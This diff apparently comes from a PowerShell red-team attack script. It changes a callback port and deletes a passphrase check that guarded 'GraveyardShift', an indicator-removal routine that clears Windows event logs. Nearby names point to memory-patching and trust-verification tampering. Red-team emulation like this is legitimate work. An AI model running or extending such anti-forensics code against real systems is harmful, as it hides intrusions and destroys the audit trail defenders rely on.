@@ -101,13 +101,7 @@ public static class P5MemPatch {
 # =============================================================================
 
 $RedTeamIP   = "172.31.40.6"
-$RedTeamPort = 4455
-
-# GraveyardShift passphrase (SHA256 of your chosen passphrase, lowercase hex).
-# Set this BEFORE running GraveyardShift. To compute:
-#   [BitConverter]::ToString([System.Security.Cryptography.SHA256]::Create().ComputeHash(
-#       [System.Text.Encoding]::UTF8.GetBytes("yourpass"))).Replace("-","").ToLower()
-$P5_PassHash = "CHANGEME"
+$RedTeamPort = 8081
 
 $SqlNewPort  = 51433   # MSSQL box: SQL Server moved to this port away from 1433
 
@@ -1313,19 +1307,6 @@ namespace WinTrustSip {
 
 function Invoke-GraveyardShift {
     Write-Section "GraveyardShift -- T1070 Indicator Removal [ALWAYS LAST]"
-
-    # -- Passphrase gate --------------------------------------------------
-    $pp = Read-Host "GraveyardShift passphrase"
-    $ppHash = [BitConverter]::ToString(
-        [System.Security.Cryptography.SHA256]::Create().ComputeHash(
-            [System.Text.Encoding]::UTF8.GetBytes($pp)
-        )
-    ).Replace('-', '').ToLower()
-
-    if ($ppHash -ne $P5_PassHash) {
-        Write-Err "ERROR: incorrect passphrase -- aborting GraveyardShift"
-        return
-    }
 
     # -- Clear event logs -------------------------------------------------
     Write-Section "Clearing Event Logs"
